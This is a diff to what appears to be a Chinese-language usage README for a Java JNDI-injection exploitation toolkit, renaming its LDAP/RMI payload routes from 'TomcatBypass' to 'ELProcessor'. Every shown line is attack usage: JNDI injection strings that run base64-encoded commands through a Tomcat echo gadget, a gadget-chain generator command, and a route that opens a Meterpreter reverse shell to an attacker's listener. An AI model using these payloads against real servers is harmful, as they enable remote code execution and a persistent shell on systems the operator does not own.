@@ -33,16 +33,16 @@
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
+${jndi:ldap://127.0.0.1:1389/ELProcessor/M-EX-TomcatEcho}
 ```
 
 + 需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
+${jndi:ldap://127.0.0.1:1389/ELProcessor/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
 ```
 
 ```
-${jndi:rmi://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
+${jndi:rmi://127.0.0.1:1389/ELProcessor/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
 ```
 
 + ysoserial
@@ -53,5 +53,5 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" -ch "cmd"
 - 支持tomcatBypass路由直接上线msf：
 - 使用msf的java/meterpreter/reverse_tcp开启监听
 ```
-ldap://127.0.0.1:1389/TomcatBypass/E-Meterpreter/msf/[msf_ip]/[msf_port]
+ldap://127.0.0.1:1389/ELProcessor/E-Meterpreter/msf/[msf_ip]/[msf_port]
 ```
